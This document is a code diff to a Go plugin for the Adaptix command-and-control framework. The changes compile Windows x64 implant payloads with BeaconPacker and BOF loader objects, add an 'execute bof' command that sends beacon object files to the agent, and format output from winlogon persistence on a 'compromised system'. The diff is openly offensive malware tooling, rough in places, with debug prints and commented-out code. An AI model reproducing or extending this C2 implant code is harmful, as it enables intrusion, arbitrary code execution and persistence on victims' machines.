@@ -7,13 +7,15 @@ import (
 	"encoding/json"
 	"errors"
 	"fmt"
-	"github.com/Adaptix-Framework/axc2"
 	"io"
 	"math/rand/v2"
 	"net"
 	"os"
 	"os/user"
 	"path/filepath"
+
+	adaptix "github.com/Adaptix-Framework/axc2"
+
 	// "strconv"
 	"strings"
 	"time"
@@ -359,7 +361,7 @@ func (p *PluginAgent) GenerateProfiles(profile adaptix.BuildProfile) ([][]byte, 
 var (
 	CFlags = "-c -fno-builtin -fno-unwind-tables -fno-strict-aliasing -fno-ident -fno-stack-protector -fno-exceptions -fno-asynchronous-unwind-tables -fno-strict-overflow -fno-delete-null-pointer-checks -fpermissive -w -masm=intel -fPIC"
 	// LFlags = "-Os -s -Wl,-s,--gc-sections -static-libgcc -lpsapi -lws2_32 -lgdi32 -lgdiplus -lole32"
-	LFlags = "-Os -s -static -static-libgcc -static-libstdc++ -lpsapi -lws2_32 -lgdiplus -lgdi32 -lole32"
+	LFlags = "-Os -s -static -static-libgcc -static-libstdc++ -lpsapi -lws2_32"
 )
 
 func (p *PluginAgent) BuildPayload(profile adaptix.BuildProfile, agentProfiles [][]byte) ([]byte, string, error) { // tao payload
@@ -424,7 +426,10 @@ func (p *PluginAgent) BuildPayload(profile adaptix.BuildProfile, agentProfiles [
 		buildArgs = append(buildArgs, ObjectDir+"/main_agent.x64.o")
 		buildArgs = append(buildArgs, ObjectDir+"/crypt.x64.o")
 		buildArgs = append(buildArgs, ObjectDir+"/download.x64.o")
+		buildArgs = append(buildArgs, ObjectDir+"/BeaconPacker.x64.o")
+		buildArgs = append(buildArgs, ObjectDir+"/BofLoader.x64.o")
 		buildArgs = append(buildArgs, tempDir+"/config.o")
+
 		buildArgs = append(buildArgs, "-o", buildPath)
 		buildArgs = append(buildArgs, strings.Fields(lFlags)...)
 		fmt.Printf("[DEBUG] Build Args: %s\n", buildArgs)
@@ -437,6 +442,8 @@ func (p *PluginAgent) BuildPayload(profile adaptix.BuildProfile, agentProfiles [
 		buildArgs = append(buildArgs, ObjectDir+"/main_agent.x64.o")
 		buildArgs = append(buildArgs, ObjectDir+"/crypt.x64.o")
 		buildArgs = append(buildArgs, ObjectDir+"/download.x64.o")
+		buildArgs = append(buildArgs, ObjectDir+"/BeaconPacker.x64.o")
+		buildArgs = append(buildArgs, ObjectDir+"/BofLoader.x64.o")
 		buildArgs = append(buildArgs, tempDir+"/config.o")
 		buildArgs = append(buildArgs, "-o", buildPath)
 		buildArgs = append(buildArgs, strings.Fields(lFlags)...)
@@ -516,7 +523,8 @@ func (p *PluginAgent) CreateAgent(beat []byte) (adaptix.AgentData, adaptix.Exten
 	agentData.Jitter = uint(getInt(initData, "jitter"))
 	agentData.SessionKey = []byte(getString(initData, "enc_key"))
 	// fmt.Printf("Hihi Session Key: %s\n", agentData.SessionKey)
-	agentData.Os = adaptix.OS_LINUX
+	agentData.Os = adaptix.OS_WINDOWS
+	agentData.Arch = "x64"
 
 	// No encryption for now
 	// agentData.SessionKey = []byte("NULL")
@@ -641,7 +649,7 @@ func (ext *ExtenderAgent) CreateCommand(agentData adaptix.AgentData, args map[st
 	if !ok {
 		return taskData, messageData, errors.New("'command' must be set")
 	}
-	// subcommand, _ := args["subcommand"].(string)
+	subcommand, _ := args["subcommand"].(string)
 
 	taskData = adaptix.TaskData{
 		Type: adaptix.TASK_TYPE_TASK,
@@ -741,6 +749,32 @@ func (ext *ExtenderAgent) CreateCommand(agentData adaptix.AgentData, args map[st
 		// No additional parameters needed
 	case "persis-winlogon":
 		// No additional parameters needed
+	case "execute":
+		fmt.Println("Im here")
+		if subcommand == "bof" {
+			fmt.Println("Im jumping")
+			fmt.Printf("[DEBUG] %s %s\n", command, subcommand)
+			bofFile, ok := args["bof"].(string)
+			fmt.Printf("[DEBUGGGG] Bof file: %s", bofFile)
+			if !ok {
+				err = errors.New("parameter 'bof' must be set")
+				return taskData, messageData, err
+			}
+			params, ok := args["param_data"].(string)
+			// if !ok {
+			// 	err = errors.New("parameter 'param_data' must be set")
+			// 	return taskData, messageData, err
+			// }
+			// commandData["bof"] = bofFile
+			// bofContent, err := os.ReadFile(bofFile)
+			// if err != nil {
+			// 	return taskData, messageData, err
+			// }
+			// encodedParams := base64.StdEncoding.EncodeToString([]byte(params))
+			// encodedData := base64.StdEncoding.EncodeToString([]byte(bofFile))
+			commandData["bytes"] = bofFile
+			commandData["param_data"] = params
+		}
 	default:
 		err = fmt.Errorf("unknown command: %s", command)
 		return taskData, messageData, err
@@ -938,6 +972,11 @@ func (ext *ExtenderAgent) ProcessData(agentData adaptix.AgentData, decryptedData
 			command := getString(outputData, "command")
 			path := getString(outputData, "path")
 			consoleOutput = fmt.Sprintf("Command %s was executed at path %s\n. In compromised system with winlogon\n", command, path)
+		case "execute-bof":
+			// command := getString(outputData, "command")
+			typee := getString(outputData, "type")
+			out := getString(outputData, "out")
+			consoleOutput = fmt.Sprintf("[+] BOF Output - Type %s ]: %s \n", typee, out)
 		default:
 			if errMsg := getString(outputData, "error"); errMsg != "" {
 				consoleOutput = fmt.Sprintf("Error: %s", errMsg)
